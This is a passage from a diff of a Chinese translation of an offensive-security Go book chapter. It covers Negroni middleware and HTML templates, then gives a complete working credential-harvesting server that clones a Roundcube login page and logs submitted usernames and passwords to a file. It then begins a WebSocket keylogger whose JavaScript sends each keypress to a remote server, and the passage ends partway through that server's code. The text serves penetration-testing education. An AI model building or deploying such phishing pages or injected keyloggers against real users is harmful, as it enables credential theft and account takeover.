+func (b *badAuth) ServeHTTP(w http.ResponseWriter, r *http.Request, next http.HandlerFunc) { ❷
+	username := r.URL.Query().Get("username") ❸
+	password := r.URL.Query().Get("password")
+	if username != b.Username || password != b.Password {
+		http.Error(w, "Unauthorized", 401)
+		return ❹
+	}
+	ctx := context.WithValue(r.Context(), "username", username) ❺
+	r = r.WithContext(ctx) ❻
+	next(w, r)
 }
 
 func hello(w http.ResponseWriter, r *http.Request) {
-    username := r.Context().Value("username").(string)
-    fmt.Fprintf(w, "Hi %s\n", username)
+	username := r.Context().Value("username").(string) ❼
+	fmt.Fprintf(w, "Hi %s\n", username)
 }
 
 func main() {
-    r := mux.NewRouter()
-    r.HandleFunc("/hello", hello).Methods("GET")
-    n := negroni.Classic()
-    n.Use(&badAuth{
-        Username: "admin",
-        Password: "password",
-    })
-    n.UseHandler(r)
-    http.ListenAndServe(":8000", n)
+	r := mux.NewRouter()
+	r.HandleFunc("/hello", hello).Methods("GET")
+	n := negroni.Classic()
+	n.Use(&badAuth{
+		Username: "admin",
+		Password: "password",
+	})
+	n.UseHandler(r)
+	http.ListenAndServe(":8000", n)
 }
 ```
 
-代码 4-5: 在处理函数中使用上下文 \([https://github.com/blackhat-go/bhg/ch-4/negroni\_example/main.go/](https://github.com/blackhat-go/bhg/ch-4/negroni_example/main.go/)\)
+*清单 4-5：在处理器中使用 context（[/ch-4/negroni_example/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-4/negroni_example/main.go)）*
 
-添加了个新的中间件，`badAuth`，进行简单的认证，纯粹是演示用。其有两个字段`Username`和`Password`，并实现了`negroni.Handler`，因为定义了之前讨论过的带有三个参数的`ServeHTTP()`。在`ServeHTTP()`方法内，先从请求中获取username和password，然后和原值比较。如果username或password不正确就停止执行，然后返回401响应。
+你添加了一个新的中间件 `badAuth`，用来模拟认证，纯粹用于演示 ❶。这个新类型有两个字段 `Username` 和 `Password`，并且实现了 `negroni.Handler`，因为它定义了前面讨论过的三参数版本的 `ServeHTTP()` 方法 ❷。在 `ServeHTTP()` 方法内，你先从请求中获取 username 和 password ❸，然后与自身的字段比较。如果 username 或 password 不正确，就停止执行，并向请求者返回 401 响应。
 
-需注意的是在调用`next()`之前返回。这样链中剩余的中间件才不会执行。如果凭证正确的话，学习下将username添加到请求上下文这一详细过程。首先调用`context.WithValue()`初始化请求上下文，在上下文中设置变量名username。然后调用`r.WithContext(ctx)`确保请求使用新的上下文。如果打算用Go写web程序，会对这种模式非常熟悉，因为会经常用到。
+注意，你是在调用 `next()` 之前返回的 ❹，这会阻止链中剩余的中间件继续执行。如果凭证正确，接下来要经过一套相当冗长的流程，把用户名添加到请求的 context 中。你先调用 `context.WithValue()`，基于请求的 context 初始化一个新 context，并在其上设置名为 `username` 的变量 ❺；然后调用 `r.WithContext(ctx)` ❻，确保请求使用你的新 context。如果你打算用 Go 编写 Web 应用，就要熟悉这种模式，因为你会经常用到它。
 
-`hello()`函数中，通过使用`Context().Value(interface{})`函数从请求上下文中获取username，该函数返回`interface{}`。由于已经知道是个字符串类型，这里就可以对类型强转。如果不能断定类型，或不确定上下文中是否有该值的话，使用`switch`处理。
+在 `hello()` 函数中，你通过 `Context().Value(interface{})` 函数从请求的 context 中获取 username，该函数本身返回 `interface{}`。由于已经知道它是字符串，这里可以使用类型断言 ❼。如果无法保证类型，或者无法保证该值一定存在于 context 中，就要用 `switch` 来做转换。
 
-编译并执行代码4-5，然后发送带有正确和错误凭证的请求。会看到下面的输出：
+构建并运行清单 4-5 的代码，向服务器发送几个请求，其中既有带正确凭证的，也有带错误凭证的。你应该会看到下面的输出：
 
-```sh
+```bash
 $ curl -i http://localhost:8000/hello
 HTTP/1.1 401 Unauthorized
 Content-Type: text/plain; charset=utf-8
 X-Content-Type-Options: nosniff
 Date: Thu, 16 Jan 2020 20:41:20 GMT
 Content-Length: 13
+
 Unauthorized
 $ curl -i 'http://localhost:8000/hello?username=admin&password=password'
 HTTP/1.1 200 OK
@@ -388,57 +393,58 @@ Content-Type: text/plain; charset=utf-8
 Hi admin
 ```
 
-使用不带凭证的请求导致中间件返回401认证错误。使用有效的凭据发送同一请求，会生成只有经过身份验证的用户才能访问到的超级机密问候语消息。
+不带凭证发出请求，会使中间件返回 401 Unauthorized 错误。带着有效凭证发送同样的请求，则会得到一条只有通过认证的用户才能访问的超级机密问候语。
 
-需要学习的东西太多了。到目前为止，处理函数中仅仅使用`fmt.FPrintf()`向`http.ResponseWriter`实例写入响应。下一部分，学习使用Go的模板包更动态的返回HTML的方法。
+要消化的内容实在不少。到目前为止，你的处理器函数只是用 `fmt.Fprintf()` 向 `http.ResponseWriter` 实例写入响应。下一节将介绍用 Go 的模板包以更动态的方式返回 HTML。
 
-### 使用模板生成HTML响应
+### 使用模板生成 HTML 响应
 
-`Templates`使用Go中的变量动态地生成内容，包括HTML。很多语言都有生成模板的第三方包。Go有两个模板包：`text/template`和 `html/template`。本章使用HTML这个包，这符合需要的上下文编码。
+模板允许你用 Go 程序中的变量动态生成内容，包括 HTML。很多语言都有可用来生成模板的第三方包。Go 有两个模板包：`text/template` 和 `html/template`。本章使用 HTML 这个包，因为它提供了你所需要的上下文感知编码。
 
-Go包的一个奇妙之处在于它是上下文感知的：根据变量在模板中的位置对变量进行不同的编码。举例，如果字符串作为href属性的URL，字符串就会被URL编码，但是相同的字符串在HTML元素中就会被HTML编码。
+Go 这个包的一个绝妙之处在于它能感知上下文：它会根据变量在模板中所处的位置，对变量进行不同的编码。例如，如果把一个字符串作为 URL 提供给 `href` 属性，该字符串会被 URL 编码；而同一个字符串如果渲染在 HTML 元素内，则会被 HTML 编码。
 
-要想创建并使用模板，首先要定义模板，其中包含占位符来指示要呈现的动态上下文数据。这种语法对使用过Paython的Jinja的人非常熟悉。渲染模板时，会传递一个变量将用作此上下文。该变量既可以是有多个字段的复杂结构，也可以是个简单的变量。
+要创建并使用模板，首先要定义模板，其中包含占位符，用来标明要渲染的动态上下文数据。用过 Python 的 Jinja 的读者会觉得它的语法很眼熟。渲染模板时，你要传给它一个变量作为这个上下文。该变量可以是带有多个字段的复杂结构，也可以是简单的基本类型变量。
 
-让我们来看下代码4-6这个例子，这是使用JavaScript创建的简单模板并生成占位符。这是个精心设计的示例来演示如何动态填充返回到浏览器的内容。
+来看清单 4-6 中的示例，它创建了一个简单的模板，并用一段 JavaScript 填充占位符。这是个刻意设计的例子，用来演示如何动态填充返回给浏览器的内容。
 
 ```go
 package main
 
 import (
-    "html/template"
-    "os"
+	"html/template"
+	"os"
 )
 
-var x = `
+var x = ` ❶
 <html>
   <body>
-    Hello {{.}}
+    Hello {{.}} ❷
   </body>
 </html>
 `
 
 func main() {
-    t, err := template.New("hello").Parse(x)
-    if err != nil {
-        panic(err)
-    }
-    t.Execute(os.Stdout, "<script>alert('world')</script>")
+	t, err := template.New("hello").Parse(x) ❸
+	if err != nil {
+		panic(err)
+	}
+	t.Execute(os.Stdout, "<script>alert('world')</script>") ❹
 }
 ```
 
-代码 4-6: HTML 模板 \([https://github.com/blackhat-go/bhg/ch-4/template\_example/main.go/](https://github.com/blackhat-go/bhg/ch-4/template_example/main.go/)\)
+*清单 4-6：HTML 模板（[/ch-4/template_example/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-4/template_example/main.go)）*
 
-做的第一件事是创建变量`x`来存储HTML模板。这里使用内嵌到代码中的字符串定义模板，但是大多数情况下需要将模板保存为文件。注意，该模板只是个简单的HTML页面。在模板内，使用这种约定来定义占位符，`variable-name`所在的地方是上下文数据中将要渲染的数据元素。记住，这可以是一个结构或其他简单的数据。本例中使用了一个点，即渲染整个上下文。如果使用单个字符串的话，这是可以的，但是有一个很大很复杂的数据结构，如结构体，通过这个点就能取到需要的字段。例如，传递给模板一个带有`Username`字段的结构体，通过使用`{{.Username}}`就能渲染该字段。
+你做的第一件事是创建名为 `x` 的变量来存储 HTML 模板 ❶。这里用代码中内嵌的字符串来定义模板，但大多数情况下，你会想把模板保存为单独的文件。注意，这个模板只不过是一个简单的 HTML 页面。在模板内，你用 `{{variable-name}}` 的约定来定义占位符，其中 `variable-name` 是上下文数据中你想要渲染的数据元素 ❷。记住，它可以是结构体或其他基本类型。本例中使用的是单独一个点，它告诉模板包你想在此处渲染整个上下文。由于这里只处理单个字符串，所以没问题；但如果有更大、更复杂的数据结构（如结构体），就可以在这个点后面加上字段名，只取你想要的字段。例如，如果你向模板传入一个带有 `Username` 字段的结构体，就可以用 `{{.Username}}` 渲染该字段。
 
-接下来，在`main()`函数中，通过调用`template.New(string)`创建一个新模板。然后调用`Parse(string)`确保是正确的模板模式，并对其解析。这两个函数一起使用返回了个`Template`类型的指针。
+接下来，在 `main()` 函数中，调用 `template.New(string)` 创建一个新模板 ❸，然后调用 `Parse(string)` 来确保模板格式正确并对其进行解析。这两个函数合起来返回一个指向 `Template` 的新指针。
 
-虽然本例只使用一个模板，但是可以将模板嵌入到其他模板中。在使用多个模板时，为了能够调用它们，对它们进行命名是很重要的。最后，调用`Execute(io.Writer, interface{})`，通过传入的参数处理模板后作为第二个参数，然后将其写入到前面的`io.Writer`中。这里使用`os.Stdout`只是为了演示用。传给`Execute()`的第二个参数是用于渲染模板的上下文。
+虽然本例只用了一个模板，但模板是可以嵌入到其他模板中的。使用多个模板时，给它们命名很重要，这样才能调用它们。最后，调用 `Execute(io.Writer, interface{})` ❹，它使用作为第二个参数传入的变量处理模板，并把结果写入提供的 `io.Writer`。出于演示目的，这里使用 `os.Stdout`。传给 `Execute()` 方法的第二个参数就是用于渲染模板的上下文。
 
-运行代码查看生成的 HTML，应该会注意到作为上下文的一部分所的脚本标记和单引号字符被正确编码了。Neat-o!
+运行后会生成 HTML，你应该会注意到，作为上下文一部分提供的 script 标签和其他恶意字符都被正确编码了。Neat-o！
 
-```sh
-$ go build -o template_example $ ./template_example
+```bash
+$ go build -o template_example
+$ ./template_example
 <html>
   <body>
     Hello &lt;script&gt;alert(&#39;world&#39;)&lt;/script&gt;
@@ -446,307 +452,318 @@ $ go build -o template_example $ ./template_example
 </html>
 ```
 
-关于模板多说一些。可以使用逻辑运算符;可以与循环和其他控制结构一起使用。可以调用内置函数，甚至能定义和暴露出任意的函数能大大地扩展模板功能。Double neat-o! 最好能深入研究这些可行性。已经超出了本书的内容，但真的很强大。
+关于模板我们还可以说很多：可以在其中使用逻辑运算符，可以配合循环和其他控制结构使用，可以调用内置函数，甚至可以定义并公开任意的辅助函数，大大扩展模板的能力。Double neat-o！我们建议你深入研究这些可能性。它们超出了本书的范围，但确实很强大。
 
-如何摆脱创建服务器和处理请求的基础知识，而是专注于更邪恶的事情。让我们来创建一个凭据收割机吧！
+不如把创建服务器和处理请求的基础知识放到一边，转而关注更邪恶的事情。来创建一个凭证收集器吧！
 
-## 凭据收割机
+## 凭证收集
 
-社会工程的主要内容之一是`credential-harvesting attack`。这种类型的攻击通过钓鱼的方式收集用户在某个网站的登录信息。这种攻击对于网上使用单个身份验证接口的组织非常有用。一旦获取到用户的凭证，就能登录到原网站访问其账户。这通常会导致该组织的外围网络遭到初步破坏。
+社会工程的主要手段之一是凭证收集（credential-harvesting）攻击。这类攻击诱使用户在原网站的克隆版本中输入凭证，从而捕获用户在特定网站上的登录信息。这种攻击对那些向互联网暴露单因素认证接口的组织很有效。一旦拿到用户的凭证，你就可以用它们登录真实网站上的账户，这通常会导致该组织的外围网络被初步攻破。
 
-对于这种类型的攻击，Go是非常棒的平台，因为能快速创建服务，因为非常容易地配置路由来解析用户的输入。可以向凭证收集服务添加更多的定制功能。但是本例，我们仍然学习基础。
+Go 是实施这类攻击的绝佳平台，因为它能快速搭建新的服务器，也很容易配置路由和解析用户提交的输入。你可以为凭证收集服务器添加许多定制和功能，但本例中，我们还是只讲基础。
 
-首先，需要克隆具有登录表单的站点。这有很多的方法。实际上，更望克隆正在使用的站点。不过，本例克隆Roundcube站点。`Roundcube`是个开源的web邮件客户端，不像商业软件那样常用，例如Microsoft Exchange，但是幸好也能让我们阐明这些概念。使用Docker 来运行 Roundcube，因为会更简单些。
+首先，你需要克隆一个带有登录表单的站点，这方面有很多选择。实际操作中，你多半会想克隆目标正在使用的站点。不过本例中，我们克隆的是 Roundcube 站点。Roundcube 是一个开源的 Web 邮件客户端，不像 Microsoft Exchange 之类的商业软件那样常用，但同样足以说明这些概念。你将使用 Docker 来运行 Roundcube，因为这样更简单。
 
-执行下面的命令就能启动自己的Roundcube服务。如果不想运行Roundcube服务也不要担心，实战源代码也有一个站点的克隆。不过，为了完整起见，我们还是加上了这个:
+执行下面的命令就能启动你自己的 Roundcube 服务器。如果你不想运行 Roundcube 服务器也不用担心，练习的源代码中带有该站点的克隆。不过为了完整起见，我们还是把它写了进来：
 
-```sh
-$ docker run --rm -it -p 127.0.0.180:80 robbertkl/roundcube
+```bash
+$ docker run --rm -it -p 127.0.0.1:80:80 robbertkl/roundcube
 ```
 
-该命令启动了一个Roundcube的Docker实例。如果浏览[http://127.0.0.1:80的话，会看到一个登录表单。通常情况下，用\`wget\`克隆一个站点和所有该站点所需要的文件，但是Roundcube使用的是JavaScript，可以防止这种情况发生。但是，可以使用Google](http://127.0.0.1:80的话，会看到一个登录表单。通常情况下，用`wget`克隆一个站点和所有该站点所需要的文件，但是Roundcube使用的是JavaScript，可以防止这种情况发生。但是，可以使用Google) Chrome来保存。在实战目录下，会看到一个文件夹的结构如代码4-7所示：
+该命令会启动一个 Roundcube 的 Docker 实例。如果你访问 `http://127.0.0.1:80`，会看到一个登录表单。通常你会用 `wget` 来克隆站点及其所需的全部文件，但 Roundcube 用到的 JavaScript 会让这种方式行不通。因此，你要改用 Google Chrome 来保存页面。在练习目录下，你会看到一个目录结构，如清单 4-7 所示。
 
-```sh
+```text
 $ tree
 .
 +-- main.go
 +-- public
-    +-- index.html
-    +-- index_files
-        +-- app.js
-        +-- common.js
-        +-- jquery-ui-1.10.4.custom.css
-        +-- jquery-ui-1.10.4.custom.min.js
-        +-- jquery.min.js
-        +-- jstz.min.js
-        +-- roundcube_logo.png
-        +-- styles.css
-        +-- ui.js
+   +-- index.html
+   +-- index_files
+       +-- app.js
+       +-- common.js
+       +-- jquery-ui-1.10.4.custom.css
+       +-- jquery-ui-1.10.4.custom.min.js
+       +-- jquery.min.js
+       +-- jstz.min.js
+       +-- roundcube_logo.png
+       +-- styles.css
+       +-- ui.js
     index.html
 ```
 
-代码 4-7: [https://github.com/blackhat-go/bhg/ch-4/credential\_harvester/](https://github.com/blackhat-go/bhg/ch-4/credential_harvester/) 文件夹结构
+*清单 4-7：`/ch-4/credential_harvester/` 的目录清单*
 
-`public`目录中的文件表示未更改的克隆登录站点。需要修改原始的登录表单来重定向输入的凭证，将它们发送给自己的服务而不是之前那个合法的服务。开始，打开`public/index.html`并找到使用POST发送登录请求的表单元素。应该看起来像下面这样：
+`public` 目录中的文件是未经改动的、克隆下来的登录站点。你需要修改原来的登录表单，重定向输入的凭证，把它们发给你自己而不是合法的服务器。首先，打开 `public/index.html`，找到用 POST 发送登录请求的 form 元素，它看起来应该像下面这样：
 
-```markup
+```html
 <form name="form" method="post" action="http://127.0.0.1/?_task=login">
 ```
 
-需要将标签为`action`的属性更改为自己的服务地址。将`action`改为`/login`并保存。现在该行看起来像下面这样：
+你需要修改这个标签的 `action` 属性，让它指向你的服务器。把 `action` 改为 `/login`，别忘了保存。现在这一行应该像下面这样：
 
-```markup
+```html
 <form name="form" method="post" action="/login">
 ```
 
-首先需要提供`public`目录中的文件，才能正确的渲染登录表单和捕获username和password。然后需要为`/login`写个`HandleFunc`来捕获username和password。还希望将捕获的凭证存储在文件中，并进行详细的日志记录。
+为了正确渲染登录表单并捕获用户名和密码，你首先需要提供 `public` 目录中的文件，然后需要为 `/login` 编写一个 `HandleFunc` 来捕获用户名和密码。你还想把捕获的凭证存到文件中，并加上详细的日志记录。
 
-只需几十行代码就可以处理所有的这些问题。代码4-8是该程序的完整代码。
+这一切只需短短几十行代码就能搞定。清单 4-8 给出了完整的程序。
 
 ```go
 package main
 
 import (
-    "net/http"
-    "os"
-    "time"
+	"net/http"
+	"os"
+	"time"
 
-    log "github.com/Sirupsen/logrus"
-    "github.com/gorilla/mux"
+	log "github.com/Sirupsen/logrus" ❶
+	"github.com/gorilla/mux"
 )
 
 func login(w http.ResponseWriter, r *http.Request) {
-    log.WithFields(log.Fields{
-        "time":       time.Now().String(),
-        "username":   r.FormValue("_user"),
-        "password":   r.FormValue("_pass"),
-        "user-agent": r.UserAgent(),
-        "ip_address": r.RemoteAddr,
-    }).Info("login attempt")
-    http.Redirect(w, r, "/", 302)
+	log.WithFields(log.Fields{ ❷
+		"time":       time.Now().String(),
+		"username":   r.FormValue("_user"), ❸
+		"password":   r.FormValue("_pass"), ❹
+		"user-agent": r.UserAgent(),
+		"ip_address": r.RemoteAddr,
+	}).Info("login attempt")
+	http.Redirect(w, r, "/", 302)
 }
 
 func main() {
-    fh, err := os.OpenFile("credentials.txt", os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0600)
-    if err != nil {
-        panic(err)
-    }
-    defer fh.Close()
-    log.SetOutput(fh)
-    r := mux.NewRouter()
-    r.HandleFunc("/login", login).Methods("POST")
-    r.PathPrefix("/").Handler(http.FileServer(http.Dir("public")))
-    log.Fatal(http.ListenAndServe(":8080", r))
+	fh, err := os.OpenFile("credentials.txt", os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0600) ❺
+	if err != nil {
+		panic(err)
+	}
+	defer fh.Close()
+	log.SetOutput(fh) ❻
+	r := mux.NewRouter()
+	r.HandleFunc("/login", login).Methods("POST") ❼
+	r.PathPrefix("/").Handler(http.FileServer(http.Dir("public"))) ❽
+	log.Fatal(http.ListenAndServe(":8080", r))
 }
 ```
 
-代码 4-8: Credential-harvesting 服务 \([https://github.com/blackhat-go/bhg/ch-4/credential\_harvester/main.go/](https://github.com/blackhat-go/bhg/ch-4/credential_harvester/main.go/)\)
+*清单 4-8：凭证收集服务器（[/ch-4/credential_harvester/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-4/credential_harvester/main.go)）*
 
-值得注意的第一件事是导入`github.com/Sirupsen/logrus`包。这是一个日志包，用来代替Go的`log`包。该包支持更多的日志配置选型来更好地处理错误。使用该包前需要先运行`go get`获取。
+首先值得注意的是，你导入了 `github.com/Sirupsen/logrus` ❶。这是一个结构化日志包，我们更喜欢用它来代替 Go 标准的 `log` 包，它提供了更多可配置的日志选项，更便于处理错误。要使用这个包，请确保事先运行过 `go get`。
 
-下一步，定义`login()`处理函数。希望这是个熟悉的模式。在该函数里，使用`log.WithFields()`记录捕获的数据。显示当前时间，请求者的用户带来，IP地址。也调用`FormValue(string)`捕获提交的`username (_user)`和`password (_pass)`的值。从`index.html`中获取这些值，并且通过定位表单的输入元素来查找`username`和`password`。服务需要明确地与存在于登录表单中的字段名称保持一致。
+接下来，定义 `login()` 处理器函数。希望这个模式你已经眼熟了。在该函数内，你用 `log.WithFields()` 写出捕获的数据 ❷：显示当前时间、请求者的 user-agent 和 IP 地址。你还调用 `FormValue(string)`，捕获提交的用户名（`_user`）❸ 和密码（`_pass`）❹ 的值。这些字段名是从 `index.html` 中得到的，只需分别找到用户名和密码对应的表单 input 元素。你的服务器必须与登录表单中字段的名称明确保持一致。
 
-下面的片段是从`index.html`中提取的，显示相关的输入项，为了清晰起见元素名称加粗:
+下面的片段摘自 `index.html`，展示了相关的 input 项，其中的元素名称是 `_user` 和 `_pass`：
 
-```markup
-<td class="input"><input name="_user" id="rcmloginuser" required="required" size="40" autocapitalize="off" autocomplete="off" type="text"></td>
-<td class="input"><input name="_pass" id="rcmloginpwd" required="required" size="40" autocapitalize="off" autocomplete="off" type="password"></td>
+```html
+<td class="input"><input name="_user" id="rcmloginuser" required="required"
+size="40" autocapitalize="off" autocomplete="off" type="text"></td>
+<td class="input"><input name="_pass" id="rcmloginpwd" required="required"
+size="40" autocapitalize="off" autocomplete="off" type="password"></td>
 ```
 
-在`main()`函数中，先打开文件用来保存捕获的数据，然后使用`log.SetOutput(io.Writer)`，传入刚创建的文件柄来配置日志，以便将数据写到文件中。接下来创建新路由，并加上处理函数`login()`。
+在 `main()` 函数中，你首先打开一个用来保存捕获数据的文件 ❺，然后调用 `log.SetOutput(io.Writer)`，把刚创建的文件句柄传给它，以配置日志包把输出写入该文件 ❻。接下来创建一个新路由器，并挂载 `login()` 处理器函数 ❼。
 
-启动服务之前，还要做一件看起来陌生的事情：告诉路由支持文件夹里的静态文件。这样Go服务就好明确地知道静态文件（图像， JavaScript，HTML）的位置。Go简化了这一过程，并提供了针对遍历目录攻击的保护。由里而外，使用`http.Dir(string)`定义希望提供文件的目录。然后将其传入到`http.FileServer(FileSystem)`，这样就为该目录创建了一个`http.Handler`。使用`PathPrefix(string)`将其加到路由上。使用`/`作为路径前缀来匹配任何尚未找到匹配的请求。注意，默认情况下从`FileServer`返回的处理器支持目录索引。这可能会泄露某些信息。当然也可以将其禁用，但是这里先不涉及了。
+在启动服务器之前，你还要做一件看起来可能有些陌生的事：告诉路由器从某个目录提供静态文件 ❽。这样，你的 Go 服务器就明确知道静态文件——图像、JavaScript、HTML——放在哪里。Go 让这件事变得简单，并提供了针对目录遍历攻击的保护。由内向外看：先用 `http.Dir(string)` 定义要提供文件的目录，其结果作为输入传给 `http.FileServer(FileSystem)`，后者为该目录创建一个 `http.Handler`。你再用 `PathPrefix(string)` 把它挂载到路由器上。用 `/` 作为路径前缀，会匹配所有尚未找到匹配项的请求。注意，默认情况下，`FileServer` 返回的处理器是支持目录索引的，这可能会泄露一些信息。可以禁用这一功能，但这里不做介绍。
 
-最后，像之前那样启动服务。构建并执行代码4-8中的代码之后，打开浏览器并浏览`http://localhost:8080`。尝试在表单中提交`username 和 password`。然后回到终端退出程序，查看`credentials.txt`显示如下：
+最后，像之前一样启动服务器。构建并运行清单 4-8 的代码后，打开浏览器访问 `http://localhost:8080`，试着在表单中提交一个用户名和密码，然后回到终端，退出程序，查看 `credentials.txt` 文件，内容如下：
 
-```sh
+```bash
 $ go build -o credential_harvester
 $ ./credential_harvester
 ^C
 $ cat credentials.txt
 INFO[0038] login attempt
-ip_address="127.0.0.1:34040" password="p@ssw0rd1!" time="2020-02-13 21:29:37.048572849 -0800 PST" user-agent="Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:51.0) Gecko/20100101 Firefox/51.0" username=bob
+ip_address="127.0.0.1:34040" password="p@ssw0rd1!" time="2020-02-13
+21:29:37.048572849 -0800 PST" user-agent="Mozilla/5.0 (X11; Ubuntu; Linux x86_64;
+rv:51.0) Gecko/20100101 Firefox/51.0" username=bob
 ```
 
-看看这些日志！可以看到用户名为bob，密码为p@ssw0rd1!。恶意的服务成功地处理了POST表单，捕获到输入的凭证，并保存到能离线查看的文件中。作为攻击者，您可以尝试针对目标组织使用这些凭证，并继续进行进一步的攻击。
+看看这些日志！你可以看到提交的用户名是 `bob`，密码是 `p@ssw0rd1!`。你的恶意服务器成功处理了表单的 POST 请求，捕获了输入的凭证，并把它们保存到文件中供离线查看。作为攻击者，你接下来可以尝试用这些凭证对目标组织发起攻击，进而继续渗透。
 
-在下一节中，将学习这种凭证收集技术的变体。不是等待表单提交，而是创建键盘记录器来实时捕获按键。
+在下一节中，你将学习这种凭证收集技术的一个变体：不再等待表单提交，而是创建一个键盘记录器来实时捕获按键。
 
-## 使用WebSocket API记录按键
+## 使用 WebSocket API 记录按键
 
-`WebSocket API (WebSockets)`是一种全双工协议，近年来越来越流行，现在很多浏览器都支持了。为web应用服务器和客户端提供了一种有效地相互通信的方式。最重要的是，服务器不需要轮询就能向客户端发送消息。
+WebSocket API（WebSockets）是一种全双工协议，近年来越来越流行，现在很多浏览器都支持。它为 Web 应用的服务器和客户端提供了一种高效的相互通信方式。最重要的是，它允许服务器无需轮询就能向客户端发送消息。
 
-`WebSockets`非常适合用于像聊天和游戏这种”实时“的应用，但同样也可以用来做恶，像在程序里注入按键记录器来捕获用户的按键。首先，假设已经确定了一个易受到跨站点脚本攻击\(第三方可以在受害者的浏览器中运行任意JavaScript的缺陷\)的应用程序，或者已经损坏了一个web服务器，可以修改程序的源代码。这两种情况都应该允许包含一个远程JavaScript文件。构建服务器的基础结构来处理和客户端的WebSocket连接并处理传入的按键。
+WebSockets 适合用来构建聊天和游戏之类的“实时”应用，但你同样可以把它用于邪恶的目的，比如向应用中注入键盘记录器，以捕获用户按下的每一个键。首先，假设你发现了一个易受跨站脚本攻击（第三方可以借此在受害者浏览器中运行任意 JavaScript 的缺陷）的应用，或者你已经攻陷了一台 Web 服务器，可以修改应用的源代码。这两种情况都应该能让你引入一个远程 JavaScript 文件。你将构建服务器基础设施，来处理来自客户端的 WebSocket 连接，并处理传入的按键。
 
-为了演示，我们使用JS Bin \([http://jsbin.com](http://jsbin.com)\)来测试负载。JS Bin是一个在线平台，开发者可以在这里测试他们的HTML和JavaScript代码。在浏览器中访问JS Bin，并在左边栏粘贴下面的HTML，完全替换掉默认代码:
+为了演示，你将使用 JS Bin（[http://jsbin.com](http://jsbin.com)）来测试你的 payload。JS Bin 是一个在线试验场，开发者可以在其中测试自己的 HTML 和 JavaScript 代码。在浏览器中打开 JS Bin，把下面的 HTML 粘贴到左侧栏中，完全替换掉默认代码：
 
-```markup
+```html
 <!DOCTYPE html>
 <html>
 <head>
-  <title>Loggin</title>
+  <title>Login</title>
 </head>
 <body>
-<script src='http://localhost:8080/k.js'></script>
-<form action='/login' method='post'> <input name='username'/>
-<input name='password'/>
-<input type="submit"/>
+ <script src='http://localhost:8080/k.js'></script>
+  <form action='/login' method='post'>
+    <input name='username'/>
+    <input name='password'/>
+    <input type="submit"/>
   </form>
 </body>
 </html>
 ```
 
-在右边栏会显示已渲染的表单。可能会注意到，已经含有了一个src属性设置为`http://localhost:8080/k.js`的script标签。这是创建WebSocket连接并将用户输入发送给服务器的JavaScript代码。
+在屏幕右侧，你会看到渲染出来的表单。你可能已经注意到，其中包含一个 `src` 属性设置为 `http://localhost:8080/k.js` 的 script 标签。这将是创建 WebSocket 连接并把用户输入发送给服务器的 JavaScript 代码。
 
-服务器现在需要做两件事：处理WebSocket和提供JavaScript文件。首先，去掉JavaScript，毕竟这是关于Go的书，而不是JavaScript。（查看[https://github.com/gopherjs/gopherjs/关于使用](https://github.com/gopherjs/gopherjs/关于使用) Go 编写 JavaScript 的说明。）JavaScript的代码如下：
+你的服务器需要做两件事：处理 WebSocket，以及提供 JavaScript 文件。先把 JavaScript 解决掉，毕竟这是一本讲 Go 的书，而不是讲 JavaScript 的书。（关于如何用 Go 编写 JavaScript，请参阅 [https://github.com/gopherjs/gopherjs/](https://github.com/gopherjs/gopherjs/)。）JavaScript 代码如下：
 
 ```javascript
 (function() {
-var conn = new WebSocket("ws://{{.}}/ws"); document.onkeypress = keypress;
-function keypress(evt) {
-s = String.fromCharCode(evt.which);
-conn.send(s); }
+    var conn = new WebSocket("ws://{{.}}/ws");
+    document.onkeypress = keypress;
+    function keypress(evt) {
+        s = String.fromCharCode(evt.which);
+        conn.send(s);
+    }
 })();
 ```
 
-JavaScript代码处理按键事件。每当键被按下，代码就通过WebSocket将按键发送到资源ws:///ws。回想一下这个 `{{.}}` 的值是一个表示当前上下文的Go模板占位符。该资源表示一个WebSocket URL ，根据传递给模板的字符串填充服务器位置信息。我们马上就会讲到。对于这个例子，先将JavaScript保存到名为 `logger.js` 的文件中。
+这段 JavaScript 代码处理按键事件。每当有键被按下，代码就通过 WebSocket 把按键发送到位于 `ws://{{.}}/ws` 的资源。回想一下，`{{.}}` 是 Go 模板的占位符，代表当前上下文。该资源是一个 WebSocket URL，其中的服务器位置信息会根据你传给模板的字符串填充，稍后我们就会讲到。在这个例子中，你把这段 JavaScript 保存到名为 `logger.js` 的文件中。
 
-但先等下，你看我们说过我们是用 `k.js` 服务! 前面的HTML也明确地使用 `k.js`。怎么了? 原来 `logger.js` 是Go的一个模板，不是真的JavaScript文件。使用 `k.js` 作为模式来匹配路由。当匹配成功，服务器就会渲染保存在logger.js中的模板，并提供WebSocket连接到的主机的上下文数据。通过查看服务器代码就能知道这是如何工作的，如代码4-9所示。
+但是等一下，你会说，我们不是说过要以 `k.js` 的名字提供它吗？前面展示的 HTML 也明确用了 `k.js`。这是怎么回事？原来 `logger.js` 是 Go 模板，不是真正的 JavaScript 文件。你将以 `k.js` 作为模式，在路由器中进行匹配。匹配成功后，服务器会渲染存放在 `logger.js` 文件中的模板，并带上上下文数据，即 WebSocket 要连接的主机。查看服务器代码就能明白它是如何工作的，如清单 4-9 所示。
 
 ```go
 package main
 
 import (
-    "flag"
-    "fmt"
-    "html/template"
-    "log"
-    "net/http"
+	"flag"
+	"fmt"
+	"html/template"
+	"log"
+	"net/http"
 
-    "github.com/gorilla/mux"
-    "github.com/gorilla/websocket"
+	"github.com/gorilla/mux"
+	"github.com/gorilla/websocket" ❶
 )
 
 var (
-    upgrader = websocket.Upgrader{
-        CheckOrigin: func(r *http.Request) bool { return true },
-    }
+	upgrader = websocket.Upgrader{ ❷
+		CheckOrigin: func(r *http.Request) bool { return true },
+	}
 
-    listenAddr string
-    wsAddr     string
-    jsTemplate *template.Template
+	listenAddr string
+	wsAddr     string
+	jsTemplate *template.Template
 )
 
 func init() {
-    flag.StringVar(&listenAddr, "listen-addr", "", "Address to listen on")
-    flag.StringVar(&wsAddr, "ws-addr", "", "Address for WebSocket connection")
-    flag.Parse()
-    var err error
-    jsTemplate, err = template.ParseFiles("logger.js")
-    if err != nil {
-        panic(err)
-    }
+	flag.StringVar(&listenAddr, "listen-addr", "", "Address to listen on")
+	flag.StringVar(&wsAddr, "ws-addr", "", "Address for WebSocket connection")
+	flag.Parse()
+	var err error
